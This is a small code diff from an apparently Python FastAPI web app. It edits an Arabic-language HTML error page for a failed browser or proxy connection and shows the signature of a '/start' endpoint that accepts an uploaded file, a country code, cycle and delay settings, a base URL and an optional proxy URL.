-        return f"""<!DOCTYPE html><html dir="rtl"><head><meta charset="utf-8"><title>Error</title><style>body{{font-family:system-ui;background:#0f172a;color:#f87171;padding:40px;max-width:800px;margin:auto}}pre{{background:#1e293b;padding:20px;border-radius:10px;border:1px solid #ef4444;color:#e2e8f0;white-space:pre-wrap;word-wrap:break-word}}a{{color:#38bdf8;text-decoration:none}}</style></head><body><h1>❌ فشل الاتصال (Browser/Proxy Error)</h1><p>غالباً المشكلة في صيغة البروكسي أو أنه غير متاح.</p><pre dir="ltr" style="text-align:left">{str(e)[:1000]}</pre><p><a href="/">← العودة للوحة التحكم</a></p></body></html>"""
+        return f"""<!DOCTYPE html><html dir="rtl"><head><meta charset="utf-8"><title>Error</title><style>body{{font-family:system-ui;background:#0f172a;color:#f87171;padding:40px;max-width:800px;margin:auto}}pre{{background:#1e293b;padding:20px;border-radius:10px;border:1px solid #ef4444;color:#e2e8f0;white-space:pre-wrap;word-wrap:break-word}}a{{color:#38bdf8;text-decoration:none}}</style></head><body><h1>❌ فشل الاتصال</h1><pre dir="ltr" style="text-align:left">{str(e)[:1000]}</pre><p><a href="/">← العودة للوحة التحكم</a></p></body></html>"""
 
 @app.post("/start")
 async def start(file: UploadFile = File(...), country_code: str = Form(...), cycles: int = Form(...), delay: int = Form(...), base_url: str = Form(...), proxy_url: str = Form(None)):
